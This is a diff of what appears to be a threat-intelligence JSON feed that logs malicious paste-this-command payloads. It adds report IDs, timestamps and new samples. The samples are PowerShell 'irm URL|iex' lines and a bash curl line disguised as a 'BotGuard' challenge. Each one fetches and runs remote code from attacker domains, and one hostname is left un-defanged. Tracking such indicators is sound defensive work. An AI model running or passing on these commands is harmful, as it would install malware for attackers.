@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 27,
-    "ReportCount": 27,
+    "DistinctPayloadCount": 30,
+    "ReportCount": 30,
     "FirstSeen": "2026-12-09T06:04:05.058000+00:00",
-    "LastSeen": "2026-12-09T18:27:31.458000+00:00",
+    "LastSeen": "2026-12-09T18:59:55.373000+00:00",
     "ReportIds": [
       "cmxfq3bxh01fh0omlelt39xzg",
       "cmxfq3w9501hd0oml1vbefpya",
@@ -32,10 +32,14 @@
       "cmxggl2ci05gc0omlv39djpdf",
       "cmxggmf2g05kq0omlyc1w5p16",
       "cmxggmle805l80omlj7b3p9iw",
-      "cmxggnehw05ma0omlhbckj5cp"
+      "cmxggnehw05ma0omlhbckj5cp",
+      "cmxghg2ov069h0oml008gxq42",
+      "cmxghn11q06cc0omli5qdcsx2",
+      "cmxght2e506i70oml07ht29kw"
     ],
     "PayloadExamples": [
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=001a|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=1270|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=2974|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=4191|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=7431|iex",
@@ -43,6 +47,7 @@
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=9e58|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a3ae|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=aafe|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=abdd|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=bea3|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=dc34|iex",
@@ -59,6 +64,7 @@
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=9ec7|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=a50c|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=bb6b|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=c3ca|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=d3b8|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=f612|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=fdfb|iex"
@@ -468,6 +474,19 @@
     ],
     "PayloadExamples": [
       "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'nggyt5kp[.]bulanimlek[.]fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    ]
+  },
+  {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'tyqkr10q.hurricanewoodwork.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-09T18:59:44.274000+00:00",
+    "LastSeen": "2026-12-09T18:59:44.274000+00:00",
+    "ReportIds": [
+      "cmxghsttp06h60omljff3nhfl"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'tyqkr10q[.]hurricanewoodwork[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
